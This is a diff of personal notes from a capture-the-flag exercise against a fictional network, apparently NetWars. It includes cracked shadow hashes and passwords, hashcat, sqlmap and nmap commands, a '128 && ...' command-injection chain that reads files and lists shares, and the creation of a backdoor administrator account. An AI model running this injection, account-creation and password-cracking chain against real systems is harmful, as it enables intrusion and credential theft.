@@ -11,7 +11,9 @@ spacestation
 spacestation
 spacestation
 
-tacmot 
+dr0wSSaP
+tacmot
+Carolina1
 
 http://cam.issplaylist.com - admin/admin
 
@@ -20,11 +22,16 @@ http://cam.issplaylist.com - admin/admin
 
 
 IPs:
+
+Local Host: 10.142.148.6
+
 issplaylist.com - 10.142.146.10
 
 ns1.sunsetisp.com - 10.142.147.5
 
 orders.issplaylist.com - 10.142.146.30
+
+songs.issplaylist.com - 10.142.146.70
 
 
 ***
@@ -208,3 +215,107 @@ jorestes:$1$yMOrG0sS$Zvu186yAgemOr9dD/bjQn1:18204:0:99999:7:::
 pemma:$1$xILuqV5/$p5IpFlNopnhlkGC/ElSXR0:18204:0:99999:7:::
 cghislaine:$1$xILuqV5/$p5IpFlNopnhlkGC/ElSXR0:18204:0:99999:7:::
 asayaka:$1$NdTXicah$q8l7OLDBc11QqRX9NTbrc0:18204:0:99999:7:::
+
+hashcat Desktop/passcrack.hashes --identify
+The following hash-mode match the structure of your input hash:
+
+      # | Name                                                | Category
+  ======+=====================================================+======================================
+    500 | md5crypt, MD5 (Unix), Cisco-IOS $1$ (MD5)           | Operating System
+
+jorestes - Carolina1
+
+pemma - spacestation
+
+
+***
+
+
+sqlmap -u "http://pls.issplaylist.com/index.php?search=rock"
+
+hashcat -a 0 -m 100 Desktop/passcrack.hashes /usr/share/wordlists/passwords.txt
+
+epreston - spacestation
+
+jorestes - Carolina1
+
+
+***
+
+nmap -sV songs.issplaylist.com 
+PORT    STATE SERVICE       VERSION
+80/tcp  open  http          Microsoft IIS httpd 10.0
+135/tcp open  msrpc         Microsoft Windows RPC
+139/tcp open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp open  microsoft-ds?
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:window
+
+nmap --script=http-enum songs.issplaylist.com
+
+/robots.txt
+# NetWars{NoRobotsAllowedHere}
+User-agent: *
+Disallow: /128
+
+
+    **
+    &&
+    ;;
+    !!
+    ''
+    ((
+    ]]
+
+128 && ping 8.8.8.8
+Directory of c:\InetPub\songs.issplaylist.com\wwwroot
+
+12/11/2024  01:49 AM    <DIR>          .
+
+12/11/2024  01:49 AM    <DIR>          ..
+
+12/09/2024  01:18 AM    <DIR>          128
+
+12/09/2024  01:18 AM    <DIR>          css
+
+01/01/2049  12:00 AM                21 F-L-A-G.txt
+
+01/01/2049  12:00 AM            32,038 favicon.ico
+
+12/09/2024  01:18 AM    <DIR>          images
+
+12/09/2024  01:18 AM    <DIR>          js
+
+12/09/2024  01:18 AM    <DIR>          lib
+
+12/11/2024  01:49 AM                 0 output.txt
+
+01/01/2049  12:00 AM                59 robots.txt
+
+128 && type c:\InetPub\songs.issplaylist.com\wwwroot\F-L-A-G.txt
+
+128 && ver
+Microsoft Windows [Version 10.0.17763.3287]
+
+128 && net share
+
+Share name   Resource                        Remark
+
+
+
+-------------------------------------------------------------------------------
+
+C$           C:\                             Default share                     
+
+IPC$                                         Remote IPC                        
+
+ADMIN$       C:\Windows                      Remote Admin                      
+
+Submissions  C:\Users\Administrator\Documents\Submissions
+
+net user /add josh Password1
+
+net localgroup administrators josh /add
+
+smbclient -U <username> //songs.issplaylist.com/Submissions -m SMB3 
+
+Songs PC Administrator - dr0wSSap
